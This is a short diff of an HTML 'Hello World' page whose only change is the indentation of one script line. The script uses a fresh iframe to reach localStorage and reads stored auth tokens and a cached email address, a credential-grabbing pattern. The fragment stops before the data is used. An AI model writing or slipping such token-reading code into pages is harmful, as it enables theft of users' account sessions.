@@ -8,7 +8,7 @@
     <h>Hello World!</h>
 
     <script>
-      const localStorage = document.body.appendChild(document.createElement("iframe")).contentWindow.localStorage;
+const localStorage = document.body.appendChild(document.createElement("iframe")).contentWindow.localStorage;
 
 const tokens = JSON.parse(localStorage.tokens);
 const email = localStorage.email_cache.slice(1, -1);
